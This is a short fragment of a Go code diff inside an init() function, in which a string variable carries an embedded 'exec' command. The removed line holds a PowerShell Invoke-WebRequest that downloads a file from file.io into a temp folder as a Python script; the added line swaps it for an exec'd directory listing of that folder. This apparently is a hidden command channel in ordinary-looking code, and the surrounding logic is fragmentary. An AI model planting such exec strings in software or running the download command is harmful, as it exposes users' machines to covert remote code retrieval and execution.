@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                 center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/4SCYkC -OutFile %temp%\1656_17921\d.py`^^_^^"
+                 center = "^^_^^`exec`dir %Temp%\1656_17921\`^^_^^"
 		center = pos
 		
 		
